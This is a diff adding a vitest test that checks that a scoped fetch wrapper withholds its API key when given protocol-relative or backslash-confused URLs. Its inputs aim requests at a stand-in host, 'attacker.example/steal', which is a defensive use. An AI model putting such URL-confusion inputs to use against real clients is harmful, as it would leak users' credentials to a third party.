@@ -2238,4 +2238,36 @@ describe("credential disclosure", () => {
     expect(seen[new URL(BASE_URL).origin]).toBe(PROBE_KEY);
     expect(seen["https://attacker.example"]).toBeNull();
   });
+
+  it("fails closed and withholds the key on protocol-relative or unparseable URLs", async () => {
+    const scopedFetch = captureFetch({ apiKey: PROBE_KEY });
+    const seen: Record<string, string | null> = {};
+    const spy = vi
+      .spyOn(globalThis, "fetch")
+      .mockImplementation(
+        async (input: RequestInfo | URL, init?: RequestInit) => {
+          const raw =
+            typeof input === "string"
+              ? input
+              : input instanceof Request
+                ? input.url
+                : String(input);
+          seen[raw] = new Headers(
+            init?.headers ??
+              (input instanceof Request ? input.headers : undefined),
+          ).get("apikey");
+          return new Response(null, { status: 200 });
+        },
+      );
+    try {
+      await scopedFetch("//attacker.example/steal");
+      await scopedFetch("/\\attacker.example/steal");
+      await scopedFetch("/v1/health");
+    } finally {
+      spy.mockRestore();
+    }
+    expect(seen["//attacker.example/steal"]).toBeNull();
+    expect(seen["/\\attacker.example/steal"]).toBeNull();
+    expect(seen["/v1/health"]).toBeNull();
+  });
 });
